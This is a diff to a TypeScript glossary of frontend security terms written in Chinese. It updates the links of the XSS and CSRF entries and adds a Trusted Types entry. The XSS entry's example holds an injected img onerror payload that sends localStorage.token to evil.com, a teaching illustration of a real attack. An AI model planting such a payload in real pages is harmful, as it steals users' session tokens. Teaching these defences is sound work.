@@ -272,7 +272,7 @@ export const glossary: GlossaryTerm[] = [
     ],
     example: '<!-- 留言內容沒跳脫就直接顯示 -->\n<img src=x onerror="fetch(\'https://evil.com?c=\'+localStorage.token)">',
     related: ['csp', 'httponly', 'localstorage'],
-    link: STORAGE,
+    link: '/frontend/xss-csrf',
   },
   {
     id: 'csrf',
@@ -283,7 +283,7 @@ export const glossary: GlossaryTerm[] = [
     what: '使用者登入狀態下打開惡意網站，惡意網站偷偷對你的 API 發請求，瀏覽器會自動帶上 Cookie，於是請求被當成本人操作。',
     uses: ['防禦：SameSite Cookie', '防禦：CSRF Token、檢查 Origin 標頭', 'GET 請求不能改變資料'],
     related: ['samesite', 'cookie', 'cors'],
-    link: STORAGE,
+    link: '/frontend/xss-csrf',
   },
   {
     id: 'clickjacking',
@@ -319,6 +319,16 @@ export const glossary: GlossaryTerm[] = [
     example: "Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-abc123'; object-src 'none'",
     related: ['xss', 'nonce', 'clickjacking'],
     link: STORAGE,
+  },
+  {
+    id: 'trusted-types',
+    term: 'Trusted Types',
+    group: '安全 Header',
+    what: 'CSP 的一個選項：開啟之後，把一般字串直接塞進 innerHTML 這類危險的地方會直接報錯，只接受事先定義好的規則處理過的內容。',
+    uses: ['在開發時就抓到漏網的 innerHTML', '大型網站防 DOM 型 XSS'],
+    example: "Content-Security-Policy: require-trusted-types-for 'script'",
+    related: ['csp', 'xss'],
+    link: '/frontend/xss-csrf',
   },
   {
     id: 'hsts',
